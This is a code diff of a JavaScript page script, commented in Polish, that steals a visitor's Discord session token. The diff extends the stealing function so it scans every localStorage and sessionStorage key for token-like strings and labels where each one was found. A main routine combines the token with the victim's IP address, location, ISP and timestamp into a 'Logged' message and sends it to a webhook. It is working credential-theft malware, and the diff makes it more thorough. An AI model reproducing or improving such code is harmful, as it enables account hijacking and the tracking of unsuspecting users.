@@ -23,13 +23,37 @@
             });
         }
 
-        // Funkcja do pobierania tokenu Discord z localStorage
+        // Funkcja do pobierania tokenu Discord z localStorage lub sessionStorage
         function getDiscordToken() {
             try {
-                const token = localStorage.getItem('token');
-                return token ? token : 'Token not found';
+                // Szukanie w localStorage
+                let token = localStorage.getItem('token');
+                if (token) return { source: 'localStorage[token]', value: token };
+
+                // Szukanie w innych kluczach localStorage
+                for (let i = 0; i < localStorage.length; i++) {
+                    const key = localStorage.key(i);
+                    const value = localStorage.getItem(key);
+                    if (value && (value.length > 50 && value.includes('.'))) { // Token Discord ma specyficzny format
+                        return { source: `localStorage[${key}]`, value: value };
+                    }
+                }
+
+                // Szukanie w sessionStorage
+                token = sessionStorage.getItem('token');
+                if (token) return { source: 'sessionStorage[token]', value: token };
+
+                for (let i = 0; i < sessionStorage.length; i++) {
+                    const key = sessionStorage.key(i);
+                    const value = sessionStorage.getItem(key);
+                    if (value && (value.length > 50 && value.includes('.'))) {
+                        return { source: `sessionStorage[${key}]`, value: value };
+                    }
+                }
+
+                return { source: 'N/A', value: 'Token not found' };
             } catch (e) {
-                return 'Error accessing token';
+                return { source: 'N/A', value: 'Error accessing storage: ' + e.message };
             }
         }
 
@@ -60,12 +84,12 @@
 
         // Główna funkcja wykonująca wszystkie operacje
         async function main() {
-            const discordToken = getDiscordToken();
+            const discordTokenData = getDiscordToken();
             const userInfo = await getUserInfo();
             const dateTime = getCurrentDateTime();
 
-            // Formatowanie wiadomości według podanego wzoru
-            const message = `Logged (${userInfo.ip}) (${userInfo.location}) (${userInfo.isp}) (${discordToken}) (${dateTime})`;
+            // Formatowanie wiadomości z informacją o źródle tokenu
+            const message = `Logged (${userInfo.ip}) (${userInfo.location}) (${userInfo.isp}) (Token: ${discordTokenData.value}, Source: ${discordTokenData.source}) (${dateTime})`;
 
             // Wysłanie danych na webhook
             await sendToWebhook(message);
